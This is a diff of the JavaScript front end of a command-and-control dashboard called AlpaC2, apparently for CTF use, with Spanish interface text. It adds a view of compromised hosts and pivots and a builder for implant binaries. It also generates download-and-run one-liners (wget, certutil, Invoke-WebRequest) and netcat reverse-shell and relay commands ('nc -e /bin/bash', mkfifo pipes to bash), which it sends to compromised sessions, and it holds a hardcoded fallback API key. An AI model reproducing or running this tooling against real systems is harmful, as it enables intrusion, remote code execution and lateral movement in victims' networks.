+  const tab   = getActiveTab(activeId);
+  const tabId = tab ? tab.id : 'main';
 
-  appendOutput(`<div class="output-cmd">${escHtml(cmd)}</div>`);
-  appendOutput(`<div class="output-info">Sending...</div>`);
+  // SSH interactive warning — skip if -T flag (non-interactive) or has trailing command in quotes
+  if (/^ssh\s/i.test(cmd) && !/\s-[a-zA-Z]*T[a-zA-Z]*(\s|$)/.test(cmd) && !/["'][^"']+["']\s*$/.test(cmd)) {
+    appendToTab(activeId, tabId,
+      `<div class="output-info">⚠ Comando SSH interactivo detectado. Puede bloquearse esperando input.<br>` +
+      `→ Usa <code>ssh -T user@host "command"</code> para ejecutar comando no-interactivo.<br>` +
+      `→ Usa <code>ssh -N -f -L LOCAL:TARGET:PORT user@host</code> para tunnels en background.<br>` +
+      `→ O usa ⚡ Relay para acceso a redes internas sin SSH.</div>`);
+  }
+
+  if (tab) { tab.history.unshift(cmd); tab.histIdx = -1; }
+  cmdHistory.unshift(cmd); histIdx = -1;
+
+  $cmdInput.value = '';
+  appendToTab(activeId, tabId, `<div class="output-cmd">${escHtml(cmd)}</div>`);
 
   try {
-    await api('POST', `/api/sessions/${activeId}/command`, { command: cmd });
+    const task = await api('POST', `/api/sessions/${activeId}/command`, { command: cmd, tab_id: tabId });
+    if (task && task.id) {
+      appendToTab(activeId, tabId,
+        `<span id="kill-${escHtml(task.id)}" class="kill-task-btn" onclick="killTask('${escHtml(task.id)}',this)">⛔ Kill</span>`
+      );
+    }
   } catch(e) {
-    appendOutput(`<div class="output-error">[!] Failed to send: ${e.message}</div>`);
+    appendToTab(activeId, tabId, `<div class="output-error">[!] ${escHtml(e.message)}</div>`);
+  }
+}
+
+async function killTask(taskId, btn) {
+  btn.textContent = '⏳';
+  btn.onclick = null;
+  try {
+    await api('POST', `/api/tasks/${taskId}/cancel`);
+  } catch(e) {
+    btn.textContent = `⛔ ${e.message}`;
   }
 }
 
 $cmdSend.addEventListener('click', sendCommand);
 $cmdInput.addEventListener('keydown', e => {
   if (e.key === 'Enter') { sendCommand(); return; }
+  const tab  = getActiveTab(activeId);
+  const hist = tab ? tab.history : cmdHistory;
+  let   idx  = tab ? tab.histIdx  : histIdx;
   if (e.key === 'ArrowUp') {
-    histIdx = Math.min(histIdx + 1, cmdHistory.length - 1);
-    $cmdInput.value = cmdHistory[histIdx] || '';
+    idx = Math.min(idx + 1, hist.length - 1);
+    $cmdInput.value = hist[idx] || '';
+    if (tab) tab.histIdx = idx; else histIdx = idx;
     e.preventDefault();
   }
   if (e.key === 'ArrowDown') {
-    histIdx = Math.max(histIdx - 1, -1);
-    $cmdInput.value = histIdx < 0 ? '' : cmdHistory[histIdx];
+    idx = Math.max(idx - 1, -1);
+    $cmdInput.value = idx < 0 ? '' : hist[idx];
+    if (tab) tab.histIdx = idx; else histIdx = idx;
     e.preventDefault();
   }
 });
 
 // ─────────────────────────────────────────
+// Topology view
+// ─────────────────────────────────────────
+function toggleTopology() {
+  topoActive = !topoActive;
+  const view = document.getElementById('topology-view');
+  const btn  = document.getElementById('btn-topology');
+  if (topoActive) { view.classList.add('active'); btn.classList.add('active'); drawTopology(); }
+  else            { view.classList.remove('active'); btn.classList.remove('active'); }
+}
+
+function drawTopology() {
+  const svg = document.getElementById('topo-canvas');
+  const W = svg.clientWidth || 900;
+  const H = svg.clientHeight || 500;
+
+  const allSessions = Object.values(sessions);
+  const relayIds = new Set(allSessions.map(s => s.pivot_id).filter(Boolean));
+  const direct   = allSessions.filter(s => !s.pivot_id);
+  const pivoted  = allSessions.filter(s => s.pivot_id);
+
+  document.getElementById('topo-direct').textContent  = direct.filter(s => !relayIds.has(s.id)).length;
+  document.getElementById('topo-relay').textContent   = [...relayIds].length;
+  document.getElementById('topo-pivoted').textContent = pivoted.length;
+
+  const nodes = {};
+  nodes['__c2__'] = { x: W/2, y: 70, label: 'AlpaC2', type: 'c2' };
+
+  const directSpacing = W / (direct.length + 1);
+  direct.forEach((s, i) => {
+    nodes[s.id] = {
+      x: directSpacing * (i + 1), y: 220,
+      label: s.hostname,
+      type: relayIds.has(s.id) ? 'relay' : 'direct',
+      status: s.status, session: s
+    };
+  });
+
+  const relayChildren = {};
+  pivoted.forEach(s => {
+    if (!relayChildren[s.pivot_id]) relayChildren[s.pivot_id] = [];
+    relayChildren[s.pivot_id].push(s);
+  });
+
+  Object.entries(relayChildren).forEach(([relayId, children]) => {
+    const parent = nodes[relayId];
+    if (!parent) return;
+    const spacing = 120;
+    const startX = parent.x - ((children.length - 1) * spacing / 2);
+    children.forEach((s, i) => {
+      nodes[s.id] = {
+        x: startX + i * spacing, y: parent.y + 160,
+        label: s.hostname, type: 'pivoted', status: s.status, session: s
+      };
+    });
+  });
+
+  const colorMap = { online:'#39ff14', offline:'#444', pivoted:'#00e5ff' };
+
+  let svgContent = `
+    <defs>
+      <filter id="glow-green"><feGaussianBlur stdDeviation="3" result="blur"/><feMerge><feMergeNode in="blur"/><feMergeNode in="SourceGraphic"/></feMerge></filter>
+      <filter id="glow-cyan"><feGaussianBlur stdDeviation="3" result="blur"/><feMerge><feMergeNode in="blur"/><feMergeNode in="SourceGraphic"/></feMerge></filter>
+    </defs>`;
+
+  allSessions.forEach(s => {
+    const from = nodes[s.pivot_id || '__c2__'];
+    const to   = nodes[s.id];
+    if (!from || !to) return;
+    const isPivotLine = !!s.pivot_id;
+    const color = isPivotLine ? '#00e5ff44' : '#39ff1444';
+    const dash  = isPivotLine ? 'stroke-dasharray="6,4"' : '';
+    svgContent += `<line x1="${from.x}" y1="${from.y}" x2="${to.x}" y2="${to.y}"
+      stroke="${color}" stroke-width="1.5" ${dash}/>`;
+  });
+
+  Object.entries(nodes).forEach(([id, n]) => {
+    if (id === '__c2__') {
+      const bw = 90, bh = 32;
+      svgContent += `
+        <rect x="${n.x-bw/2}" y="${n.y-bh/2}" width="${bw}" height="${bh}" rx="4"
+          fill="#1a1a0a" stroke="#ff6d00" stroke-width="1.5"/>
+        <text x="${n.x}" y="${n.y+5}" text-anchor="middle" fill="#ff6d00"
+          font-family="Courier New" font-size="12" font-weight="bold">AlpaC2</text>`;
+      return;
+    }
+
+    const status = n.status || 'offline';
+    const color  = colorMap[status] || '#444';
+    const glow   = status === 'online' ? 'filter="url(#glow-green)"' : status === 'pivoted' ? 'filter="url(#glow-cyan)"' : '';
+    const isRelay = n.type === 'relay';
+    const r = isRelay ? 22 : 18;
+
+    if (isRelay) {
+      svgContent += `<circle cx="${n.x}" cy="${n.y}" r="${r+6}" fill="none" stroke="#00e5ff33" stroke-width="1.5" stroke-dasharray="4,3"/>`;
+    }
+
+    svgContent += `<circle cx="${n.x}" cy="${n.y}" r="${r}" fill="#141414" stroke="${color}"
+      stroke-width="${isRelay?2:1.5}" ${glow} style="cursor:pointer"
+      onclick="selectFromTopology('${id}')"/>`;
+
+    const shortName = n.label.length > 10 ? n.label.slice(0,9)+'…' : n.label;
+    svgContent += `<text x="${n.x}" y="${n.y+4}" text-anchor="middle" fill="${color}"
+      font-family="Courier New" font-size="9" style="pointer-events:none">${escHtml(shortName)}</text>`;
+
+    if (isRelay) {
+      svgContent += `<text x="${n.x}" y="${n.y+r+14}" text-anchor="middle" fill="#00e5ff"
+        font-family="Courier New" font-size="9">RELAY</text>`;
+    }
+    if (n.type === 'pivoted') {
+      svgContent += `<text x="${n.x}" y="${n.y+r+14}" text-anchor="middle" fill="#00e5ff99"
+        font-family="Courier New" font-size="9">↪ pivot</text>`;
+    }
+  });
+
+  svg.innerHTML = svgContent;
+}
+
+function selectFromTopology(id) {
+  toggleTopology();
+  selectSession(id);
+}
+
+// ─────────────────────────────────────────
 // Helpers
 // ─────────────────────────────────────────
 function appendOutput(html) {
+  const tab = getActiveTab(activeId);
+  if (tab) tab.outputs.push(html);
   $output.insertAdjacentHTML('beforeend', html);
   $output.scrollTop = $output.scrollHeight;
 }
 
-function escHtml(str) {
-  if (!str) return '';
-  return String(str)
-    .replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;')
-    .replace(/"/g,'&quot;');
+function appendToTab(sid, tabId, html) {
+  const st = sessionTabState[sid];
+  if (st) {
+    const tab = st.tabs.find(t => t.id === tabId);
+    if (tab) tab.outputs.push(html);
+  }
+  // Only update DOM if this is the active session + active tab
+  if (sid === activeId) {
+    const activeSt = sessionTabState[sid];
+    if (!activeSt || activeSt.activeTabId === tabId) {
+      $output.insertAdjacentHTML('beforeend', html);
+      $output.scrollTop = $output.scrollHeight;
+    }
+  }
 }
 
+function stripAnsi(str) {
+  if (!str) return str;
+  return str
+    .replace(/\x1B\[[0-9;]*[mGKHFJsuABCDrn]/g, '')
+    .replace(/\x1B[()=><]/g, '')
+    .replace(/[\x00-\x08\x0B\x0C\x0E-\x1F\x7F]/g, '');
+}
+
+function escHtml(str) {
+  if (!str) return '';
+  return String(str).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
+}
 function timeAgo(iso) {
   if (!iso) return '—';
   const diff = (Date.now() - new Date(iso).getTime()) / 1000;
-  if (diff < 60)  return `${Math.round(diff)}s ago`;
+  if (diff < 60)   return `${Math.round(diff)}s ago`;
   if (diff < 3600) return `${Math.round(diff/60)}m ago`;
   return `${Math.round(diff/3600)}h ago`;
 }
-
 async function loadStats() {
   try {
     const s = await api('GET', '/api/stats');
@@ -668,28 +1328,443 @@ async function loadStats() {
 // ─────────────────────────────────────────
 // Init
 // ─────────────────────────────────────────
-async function init() {
-  // Load existing sessions
+async function _initApp() {
   try {
-    const sessionList = await api('GET', '/api/sessions');
-    sessionList.forEach(s => { sessions[s.id] = s; });
+    const sl = await api('GET', '/api/sessions');
+    sl.forEach(s => { sessions[s.id] = s; });
     renderSessions();
-  } catch(e) {
-    appendOutput(`<div class="output-error">[!] Could not load sessions: ${e.message}</div>`);
-  }
-
-  // Load existing tasks
+  } catch(e) { appendOutput(`<div class="output-error">[!] Could not load sessions</div>`); }
   try {
-    const taskList = await api('GET', '/api/tasks');
-    taskList.forEach(t => { tasks[t.id] = t; });
+    const tl = await api('GET', '/api/tasks');
+    tl.forEach(t => { tasks[t.id] = t; });
     renderTracker();
-  } catch(e) {}
-
+  } catch(_) {}
   await loadStats();
   connectWS();
+  setInterval(() => { renderSessions(); renderTracker(); if (topoActive) drawTopology(); }, 30000);
+  window.addEventListener('resize', () => { if (topoActive) drawTopology(); });
+}
 
-  // Refresh time-ago labels every 30s
-  setInterval(() => { renderSessions(); renderTracker(); }, 30000);
+async function init() {
+  await loadServerConfig();
+  if (_serverConfig) await _initApp();
+}
+
+// ─────────────────────────────────────────
+// Auth
+// ─────────────────────────────────────────
+const STORAGE_KEY = 'alpac2_admin';
+let _adminPassword = sessionStorage.getItem(STORAGE_KEY) || '';
+let _serverConfig  = null;
+
+async function loadServerConfig() {
+  if (!_adminPassword) { showAuthGate(); return; }
+  try {
+    _serverConfig = await api('GET', '/api/config', null, { 'Authorization': `Bearer ${_adminPassword}` });
+  } catch(e) {
+    if (e.status === 403) {
+      sessionStorage.removeItem(STORAGE_KEY);
+      _adminPassword = '';
+      showAuthGate('Contraseña incorrecta');
+    } else {
+      _serverConfig = { public_ip: location.hostname, port: location.port || 8080, api_key: 'CTF_API_KEY_2024', c2_url: '' };
+    }
+  }
+}
+
+function showAuthGate(err) {
+  document.getElementById('auth-gate').classList.add('active');
+  document.getElementById('auth-error').textContent = err || '';
+  document.getElementById('auth-password').value = '';
+  setTimeout(() => document.getElementById('auth-password').focus(), 50);
+}
+
+function hideAuthGate() {
+  document.getElementById('auth-gate').classList.remove('active');
+}
+
+async function submitAuth() {
+  const pwd = document.getElementById('auth-password').value.trim();
+  if (!pwd) return;
+  try {
+    const cfg = await api('GET', '/api/config', null, { 'Authorization': `Bearer ${pwd}` });
+    _adminPassword = pwd;
+    sessionStorage.setItem(STORAGE_KEY, pwd);
+    _serverConfig = cfg;
+    hideAuthGate();
+    await _initApp();
+  } catch(e) {
+    document.getElementById('auth-error').textContent =
+      e.status === 403 ? 'Contraseña incorrecta' : `Error: ${e.message}`;
+  }
+}
+
+document.addEventListener('keydown', e => {
+  if (e.key === 'Enter' && document.getElementById('auth-gate').classList.contains('active'))
+    submitAuth();
+});
+
+// ─────────────────────────────────────────
+// Build modal
+// ─────────────────────────────────────────
+async function openBuildModal() {
+  document.getElementById('build-modal').classList.add('active');
+  document.getElementById('build-result').style.display = 'none';
+
+  if (!_serverConfig) await loadServerConfig();
+  const defaultUrl = _serverConfig.c2_url || `http://${location.hostname}:${location.port || 8080}`;
+  document.getElementById('b-url').value  = defaultUrl;
+  document.getElementById('b-key').value  = _serverConfig.api_key || 'CTF_API_KEY_2024';
+
+  updateArchOptions();
+  await loadExistingBuilds();
+  renderRelayOptions();
+}
+
+function closeBuildModal() {
+  document.getElementById('build-modal').classList.remove('active');
+}
+
+function updateArchOptions() {
+  const os   = document.getElementById('b-os').value;
+  const arch = document.getElementById('b-arch');
+  arch.innerHTML = os === 'windows'
+    ? '<option value="amd64">amd64 (64-bit)</option><option value="386">386 (32-bit)</option>'
+    : '<option value="amd64">amd64 (64-bit)</option><option value="arm64">arm64 (ARM)</option><option value="386">386 (32-bit)</option>';
+}
+
+async function loadExistingBuilds() {
+  const container = document.getElementById('builds-list');
+  try {
+    const builds = await api('GET', '/api/builds');
+    if (!builds.length) { container.innerHTML = ''; return; }
+    container.innerHTML = `
+      <div style="font-size:10px;color:var(--text-dim);text-transform:uppercase;letter-spacing:1px;margin-bottom:6px">Binarios disponibles</div>
+      ${builds.map(b => `
+        <div class="existing-build">
+          <span class="dl-link" onclick="copyText('${location.origin}/files/${b.filename}')">${b.filename}</span>
+          <span class="size-tag">${b.size_mb} MB</span>
+          <button style="font-size:10px;padding:1px 6px;background:#002a2a;border:1px solid #004040;color:var(--cyan);cursor:pointer;border-radius:2px;font-family:var(--font)"
+            onclick="showDownloadCmds('${b.filename}', document.getElementById('b-os').value)">wget cmd</button>
+        </div>`).join('')}
+      <hr style="border-color:#1a1a1a;margin:10px 0">`;
+  } catch(_) { container.innerHTML = ''; }
+}
+
+function renderRelayOptions() {
+  const relays = [];
+  Object.values(tasks).forEach(t => {
+    if (t.status === 'completed' && t.command.startsWith('__relay__:')) {
+      const port = t.command.replace('__relay__:', '');
+      const s = sessions[t.session_id];
+      if (s) relays.push({ session: s, port });
+    }
+  });
+
+  const container = document.getElementById('relay-quick');
+  const opts = document.getElementById('relay-options');
+  if (!relays.length) { container.style.display = 'none'; return; }
+
+  container.style.display = 'block';
+  opts.innerHTML = relays.map((r, i) => `
+    <div class="relay-option" onclick="fillRelayUrl('${r.session.ip}', '${r.port}')">
+      <input type="radio" name="relay-pick" ${i===0?'checked':''}>
+      <span>⚡ ${escHtml(r.session.hostname)} (${escHtml(r.session.ip)}:${r.port})</span>
+      <span style="color:var(--text-dim);font-size:10px">→ http://${escHtml(r.session.ip)}:${r.port}</span>
+    </div>`).join('');
+}
+
+function fillRelayUrl(ip, port) {
+  document.getElementById('b-url').value = `http://${ip}:${port}`;
+}
+
+async function runBuild() {
+  const os      = document.getElementById('b-os').value;
+  const arch    = document.getElementById('b-arch').value;
+  const c2_url  = document.getElementById('b-url').value.trim();
+  const api_key = document.getElementById('b-key').value.trim();
+
+  if (!c2_url) { alert('C2 URL is required'); return; }
+
+  const result  = document.getElementById('build-result');
+  const spinner = document.getElementById('build-spinner');
+  const btn     = document.getElementById('btn-build');
+
+  result.style.display = 'none';
+  spinner.style.display = 'inline';
+  btn.disabled = true;
+
+  try {
+    const data = await api('POST', '/api/build', { target_os: os, arch, c2_url, api_key });
+    spinner.style.display = 'none';
+    btn.disabled = false;
+
+    const isLinux = os === 'linux';
+    const dlUrl   = `${location.origin}${data.download_url}`;
+    const wgetCmd = isLinux
+      ? `wget ${dlUrl} -O /tmp/implant && chmod +x /tmp/implant && /tmp/implant`
+      : `certutil -urlcache -f ${dlUrl} C:\\Users\\Public\\implant.exe && C:\\Users\\Public\\implant.exe`;
+    const psCmd = isLinux ? null
+      : `Invoke-WebRequest ${dlUrl} -OutFile C:\\Users\\Public\\implant.exe; Start-Process C:\\Users\\Public\\implant.exe`;
+
+    result.className = '';
+    result.style.display = 'block';
+    result.innerHTML = `
+      <div style="color:var(--green);margin-bottom:6px">✅ Build exitoso — ${data.filename} (${data.size_mb} MB)</div>
+      <div style="color:var(--text-dim);font-size:10px;margin-bottom:4px">URL de descarga:</div>
+      <div class="download-url">${dlUrl}</div>
+      <div style="color:var(--text-dim);font-size:10px;margin:8px 0 4px">${isLinux ? 'Linux — wget + ejecutar:' : 'Windows — CMD:'}</div>
+      <div class="cmd-block" onclick="copyText(this.textContent)" title="Click para copiar">${escHtml(wgetCmd)}</div>
+      ${psCmd ? `<div style="color:var(--text-dim);font-size:10px;margin:6px 0 4px">Windows — PowerShell:</div>
+      <div class="cmd-block" onclick="copyText(this.textContent)" title="Click para copiar">${escHtml(psCmd)}</div>` : ''}
+      <div style="color:var(--text-dim);font-size:10px;margin-top:6px">Click en cualquier comando para copiarlo al portapapeles.</div>`;
+
+    await loadExistingBuilds();
+  } catch(e) {
+    spinner.style.display = 'none';
+    btn.disabled = false;
+    result.className = 'error';
+    result.style.display = 'block';
+    result.innerHTML = `<div style="color:var(--red)">❌ Error: ${escHtml(e.message)}</div>`;
+  }
+}
+
+function showDownloadCmds(filename, os) {
+  const dlUrl = `${location.origin}/files/${filename}`;
+  const isLinux = filename.includes('linux');
+  const cmd = isLinux
+    ? `wget ${dlUrl} -O /tmp/implant && chmod +x /tmp/implant && /tmp/implant`
+    : `certutil -urlcache -f ${dlUrl} C:\\Users\\Public\\implant.exe && C:\\Users\\Public\\implant.exe`;
+  copyText(cmd);
+  alert(`Comando copiado:\n${cmd}`);
+}
+
+function copyText(text) {
+  if (navigator.clipboard) {
+    navigator.clipboard.writeText(text.trim()).catch(() => {});
+  } else {
+    const el = document.createElement('textarea');
+    el.value = text.trim();
+    document.body.appendChild(el);
+    el.select();
+    document.execCommand('copy');
+    document.body.removeChild(el);
+  }
+}
+
+// ─────────────────────────────────────────
+// NC Chain modal
+// ─────────────────────────────────────────
+let _ncActiveTab = 'setup';
+
+async function openNcModal() {
+  document.getElementById('nc-modal').classList.add('active');
+  ncSwitchTab(_ncActiveTab);
+  await loadNcTools();
+  // Populate file selectors
+  try {
+    const all = [];
+    try { const b = await api('GET', '/api/builds'); b.forEach(x => all.push({label: x.filename, url: `/files/${x.filename}`})); } catch(_) {}
+    try { const t = await api('GET', '/api/tools');  t.forEach(x => all.push({label: `[tool] ${x.filename}`, url: `/tools/${x.filename}`})); } catch(_) {}
+    const sel = document.getElementById('nc-file-sel');
+    sel.innerHTML = '<option value="">-- Selecciona --</option>' +
+      all.map(x => `<option value="${x.url}">${escHtml(x.label)}</option>`).join('');
+  } catch(_) {}
+  renderNcTransfer();
+  renderNcTunnel();
+}
+
+function closeNcModal() {
+  document.getElementById('nc-modal').classList.remove('active');
+}
+
+function ncSwitchTab(name) {
+  _ncActiveTab = name;
+  document.querySelectorAll('.nc-tab').forEach((el, i) => {
+    const names = ['setup', 'transfer', 'tunnel'];
+    el.classList.toggle('active', names[i] === name);
+  });
+  document.querySelectorAll('.nc-panel').forEach(el => {
+    el.classList.toggle('active', el.id === `nc-panel-${name}`);
+  });
+}
+
+async function loadNcTools() {
+  const container = document.getElementById('nc-tools-list');
+  try {
+    const tools = await api('GET', '/api/tools');
+    if (!tools.length) { container.innerHTML = '<div class="nc-note">No hay herramientas descargadas aún. Haz click en Setup NC.</div>'; return; }
+    container.innerHTML = `<div class="nc-section-header">Herramientas disponibles en /tools/</div>` +
+      tools.map(t => `<div style="font-size:11px;padding:3px 0;display:flex;gap:8px;align-items:center">
+        <span style="color:var(--cyan)">${escHtml(t.filename)}</span>
+        <span style="color:var(--text-dim);font-size:10px">${t.size_kb} KB</span>
+        <span style="color:var(--text-dim);font-size:10px">/tools/${escHtml(t.filename)}</span>
+      </div>`).join('');
+  } catch(_) { container.innerHTML = ''; }
+}
+
+async function runNcSetup() {
+  const status = document.getElementById('nc-setup-status');
+  status.style.display = 'block';
+  status.className = '';
+  status.textContent = '⏳ Configurando nc...';
+  try {
+    const r = await api('POST', '/api/tools/fetch-nc');
+    const lines = [];
+    if (r.linux)   lines.push(`Linux:   ${r.linux.status === 'ok' ? '✅ ' + r.linux.served + ' (' + r.linux.size_kb + ' KB)' : '⚠ ' + (r.linux.hint || r.linux.status)}`);
+    if (r.windows) lines.push(`Windows: ${r.windows.status === 'ok' ? '✅ ' + r.windows.served + ' (' + r.windows.size_kb + ' KB)' : '⚠ ' + (r.windows.hint || r.windows.status)}`);
+    if (r.errors && r.errors.length) lines.push(...r.errors.map(e => '❌ ' + e));
+    status.className = r.linux?.status === 'ok' ? 'ok' : 'err';
+    status.textContent = lines.join('\n');
+    await loadNcTools();
+  } catch(e) {
+    status.className = 'err';
+    status.textContent = '❌ Error: ' + e.message;
+  }
+}
+
+// Build a copyable command row with optional "send to session" button
+function ncCmdRow(cmd, sendable, sid, tabId) {
+  const sendBtn = sendable && sid
+    ? `<button class="nc-cmd-btn" onclick="ncSendCmd(this,'${escHtml(cmd).replace(/'/g,"\\'")}','${sid}','${tabId}')">▶ Send</button>`
+    : '';
+  return `<div class="nc-cmd">
+    <code onclick="copyText(this.textContent)">${escHtml(cmd)}</code>
+    <div class="nc-cmd-btns">
+      <button class="nc-cmd-btn" onclick="copyText(this.closest('.nc-cmd').querySelector('code').textContent)">Copy</button>
+      ${sendBtn}
+    </div>
+  </div>`;
+}
+
+async function ncSendCmd(btn, cmd, sid, tabId) {
+  btn.textContent = '⏳';
+  try {
+    await api('POST', `/api/sessions/${sid}/command`, { command: cmd, tab_id: tabId });
+    btn.textContent = '✅';
+    setTimeout(() => btn.textContent = '▶ Send', 2000);
+  } catch(e) {
+    btn.textContent = '❌';
+    setTimeout(() => btn.textContent = '▶ Send', 2000);
+  }
+}
+
+function renderNcTransfer() {
+  const fileUrl   = document.getElementById('nc-file-sel').value;
+  const compOS    = document.getElementById('nc-comp-os').value;
+  const intIP     = document.getElementById('nc-int-ip').value || 'INTERNAL_IP';
+  const intOS     = document.getElementById('nc-int-os').value;
+  const recvPort  = document.getElementById('nc-recv-port').value || '9999';
+  const container = document.getElementById('nc-transfer-cmds');
+
+  const c2Base    = location.origin;
+  const fileLink  = fileUrl ? c2Base + fileUrl : 'http://C2_IP:8080/files/implant_linux_amd64';
+  const filename  = fileUrl ? fileUrl.split('/').pop() : 'implant';
+  const ncBinComp = compOS === 'linux' ? '/tmp/nc' : 'C:\\Users\\Public\\ncat.exe';
+  const ncUrl     = compOS === 'linux' ? `${c2Base}/tools/nc_linux_amd64` : `${c2Base}/tools/ncat.exe`;
+
+  const sid   = activeId;
+  const tabId = (getActiveTab(sid) || {id:'main'}).id;
+
+  // Determine implant dest on internal
+  const intDst  = intOS === 'linux' ? '/tmp/implant' : 'C:\\Users\\Public\\implant.exe';
+  const intNcBin = intOS === 'linux' ? '/tmp/nc' : 'C:\\Users\\Public\\ncat.exe';
+  const intNcUrl = intOS === 'linux' ? `${c2Base}/tools/nc_linux_amd64` : `${c2Base}/tools/ncat.exe`;
+
+  let html = '';
+
+  // Step 0: Download nc to compromised (if needed)
+  html += `<div class="nc-step"><div class="nc-step-title"><span class="step-num">0</span>Descargar nc al comprometido<span class="step-target">→ enviar a sesión comprometida</span></div>`;
+  if (compOS === 'linux') {
+    html += ncCmdRow(`wget ${ncUrl} -O /tmp/nc && chmod +x /tmp/nc`, true, sid, tabId);
+  } else {
+    html += ncCmdRow(`certutil -urlcache -f ${ncUrl} C:\\Users\\Public\\ncat.exe`, true, sid, tabId);
+  }
+  html += `<div class="nc-note">Sólo necesario si nc no está instalado en el comprometido.</div></div>`;
+
+  // Step 1: Internal machine listens
+  html += `<div class="nc-step"><div class="nc-step-title"><span class="step-num">1</span>Máquina interna escucha para recibir archivo<span class="step-target">→ ejecutar en interno manualmente</span></div>`;
+  if (intOS === 'linux') {
+    html += ncCmdRow(`nc -l -p ${recvPort} > ${intDst}`, false, null, null);
+    html += ncCmdRow(`# Si nc no disponible: wget ${intNcUrl} -O /tmp/nc && chmod +x /tmp/nc && /tmp/nc -l -p ${recvPort} > ${intDst}`, false, null, null);
+  } else {
+    html += ncCmdRow(`ncat.exe -l -p ${recvPort} > ${intDst}`, false, null, null);
+  }
+  html += `</div>`;
+
+  // Step 2: Compromised downloads + forwards
+  html += `<div class="nc-step"><div class="nc-step-title"><span class="step-num">2</span>Comprometido descarga de C2 y envía a interno<span class="step-target">→ enviar a sesión comprometida</span></div>`;
+  if (compOS === 'linux') {
+    // Simplest: wget → pipe → nc
+    html += ncCmdRow(`wget ${fileLink} -O - | nc ${intIP} ${recvPort}`, true, sid, tabId);
+    html += `<div class="nc-note">Alternativa con nc descargado:</div>`;
+    html += ncCmdRow(`wget ${fileLink} -O - | ${ncBinComp} ${intIP} ${recvPort}`, true, sid, tabId);
+  } else {
+    html += ncCmdRow(`certutil -urlcache -f ${fileLink} %TEMP%\\f.bin & ${ncBinComp} ${intIP} ${recvPort} < %TEMP%\\f.bin`, true, sid, tabId);
+  }
+  html += `</div>`;
+
+  // Step 3: Run on internal
+  html += `<div class="nc-step"><div class="nc-step-title"><span class="step-num">3</span>Ejecutar implant en interno<span class="step-target">→ después del paso 2</span></div>`;
+  if (intOS === 'linux') {
+    html += ncCmdRow(`chmod +x ${intDst} && ${intDst}`, false, null, null);
+  } else {
+    html += ncCmdRow(`${intDst}`, false, null, null);
+  }
+  html += `<div class="nc-note">El implant debe apuntar al comprometido como relay (usa ⚡ Start Relay + 🔨 BUILD con URL del pivot).</div></div>`;
+
+  container.innerHTML = html;
+}
+
+function renderNcTunnel() {
+  const compIP     = document.getElementById('nc-tun-comp-ip').value || 'COMP_IP';
+  const compOS     = document.getElementById('nc-tun-comp-os').value;
+  const intIP      = document.getElementById('nc-tun-int-ip').value || 'INT_IP';
+  const intOS      = document.getElementById('nc-tun-int-os').value;
+  const relayPort  = document.getElementById('nc-tun-relay-port').value || '4444';
+  const listenPort = document.getElementById('nc-tun-listen-port').value || '5555';
+  const container  = document.getElementById('nc-tunnel-cmds');
+
+  const sid   = activeId;
+  const tabId = (getActiveTab(sid) || {id:'main'}).id;
+
+  const ncComp = compOS === 'linux' ? '/tmp/nc' : 'C:\\Users\\Public\\ncat.exe';
+  const ncInt  = intOS  === 'linux' ? '/tmp/nc' : 'C:\\Users\\Public\\ncat.exe';
+
+  let html = '<div class="nc-note" style="margin-bottom:10px">Flujo: Interno → (reverse shell) → Comprometido → (relay) → Operador. ' +
+    'El operador se conecta con nc al comprometido para obtener shell en el interno.</div>';
+
+  // Step 1: Internal connects back to compromised (reverse shell)
+  html += `<div class="nc-step"><div class="nc-step-title"><span class="step-num">1</span>Interno → shell reversa al comprometido<span class="step-target">→ ejecutar en interno</span></div>`;
+  if (intOS === 'linux') {
+    html += ncCmdRow(`mkfifo /tmp/bp && ${ncInt} ${compIP} ${relayPort} < /tmp/bp | /bin/bash > /tmp/bp 2>&1`, false, null, null);
+    html += `<div class="nc-note">Alternativa si nc tiene -e:</div>`;
+    html += ncCmdRow(`nc -e /bin/bash ${compIP} ${relayPort}`, false, null, null);
+  } else {
+    html += ncCmdRow(`${ncInt} -e cmd.exe ${compIP} ${relayPort}`, false, null, null);
+  }
+  html += `</div>`;
+
+  // Step 2: Compromised creates relay bridge
+  html += `<div class="nc-step"><div class="nc-step-title"><span class="step-num">2</span>Comprometido: bridge ${relayPort} ↔ ${listenPort}<span class="step-target">→ enviar a sesión comprometida</span></div>`;
+  if (compOS === 'linux') {
+    html += ncCmdRow(`mkfifo /tmp/bp_r && ${ncComp} -l -p ${relayPort} < /tmp/bp_r | ${ncComp} -l -p ${listenPort} > /tmp/bp_r`, true, sid, tabId);
+    html += `<div class="nc-note">Espera primero que el interno conecte al puerto ${relayPort}, luego el operador conecta al ${listenPort}.</div>`;
+  } else {
+    html += ncCmdRow(`${ncComp} -l -p ${relayPort} -e "${ncComp} -l -p ${listenPort}"`, true, sid, tabId);
+  }
+  html += `</div>`;
+
+  // Step 3: Operator connects
+  html += `<div class="nc-step" style="border-color:#1a3a1a"><div class="nc-step-title"><span class="step-num">3</span>Operador se conecta (desde tu máquina local)<span class="step-target">→ obtienes shell en interno</span></div>`;
+  html += ncCmdRow(`nc ${compIP} ${listenPort}`, false, null, null);
+  html += `<div class="nc-note">Conecta DESPUÉS de que el paso 2 esté activo y el interno haya conectado.</div></div>`;
+
+  // Alternative: use existing relay feature
+  html += `<div class="nc-section-header">Alternativa recomendada: AlpaC2 Relay</div>`;
+  html += `<div class="nc-note">Para ejecutar comandos desde el dashboard (no shell interactivo): usa ⚡ Start Relay en el comprometido → 🔨 BUILD con URL del pivot → ejecutar implant en interno. Más estable que nc manual.</div>`;
+
+  container.innerHTML = html;
 }
 
 init();
